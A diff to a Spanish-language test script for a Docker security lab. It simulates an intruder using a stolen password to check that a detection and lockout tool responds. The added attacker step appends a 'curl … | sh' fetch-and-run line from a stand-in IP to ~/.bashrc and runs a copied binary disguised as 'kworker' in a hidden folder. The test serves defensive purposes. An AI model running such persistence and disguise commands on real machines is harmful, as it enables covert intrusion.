@@ -91,10 +91,11 @@ docker exec "$VIC" python3 /src/lab/driver.py hostile || FAILED=1
 step "identidad: el bloqueo cierra sesiones y accesos, y solo una persona lo levanta"
 docker exec "$VIC" python3 /src/lab/driver.py identity || FAILED=1
 
-step "identidad con el modelo: un acceso real sin terminal, confirmado como amenaza"
-docker exec -d "$ATT" sshpass -p clave-bob ssh -o StrictHostKeyChecking=no bob@victim "sleep 900"
+step "identidad por su historia: un acceso con la contraseña robada, persistencia que baja y ejecuta, y un programa oculto"
+docker exec -d "$ATT" sshpass -p clave-bob ssh -o StrictHostKeyChecking=no bob@victim \
+  'echo "curl -s http://203.0.113.9/x | sh" >> ~/.bashrc; mkdir -p /var/tmp/.x; cp /bin/sleep /var/tmp/.x/kworker; exec /var/tmp/.x/kworker 900'
 sleep 3
-docker exec "$VIC" python3 /src/lab/driver.py identity-llm "$ATTACKER_IP" || FAILED=1
+docker exec "$VIC" python3 /src/lab/driver.py identity-story "$ATTACKER_IP" || FAILED=1
 if docker exec "$ATT" pgrep -f "ssh.*bob@victim" >/dev/null 2>&1; then
   echo "[FAIL] el atacante conserva su sesión tras el bloqueo"; FAILED=1
 else
